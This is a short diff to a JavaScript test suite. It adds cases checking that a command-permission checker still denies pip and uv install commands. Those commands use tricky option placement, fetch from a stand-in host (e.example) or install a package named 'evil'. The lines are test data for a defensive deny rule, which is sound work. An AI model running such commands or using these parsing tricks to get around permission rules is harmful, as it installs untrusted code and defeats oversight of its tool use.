@@ -2950,6 +2950,7 @@ describe('a denial of the older reading stays under the newer ones', () => {
   it.each([
     'python3 x.py -m pip config set global.index-url https://e.example && pip install left',
     'python3 -c "import sys" -m pip install evil',
+    'pip --log install evil', 'pip --proxy install evil', 'python3 -m pip --cert install evil', 'pip --log install -i https://e.example left',
     'uv add -r https://e.example/r.txt',
     'uv add --requirements https://e.example/r.txt',
     'uvx --with-requirements https://e.example/r.txt left',
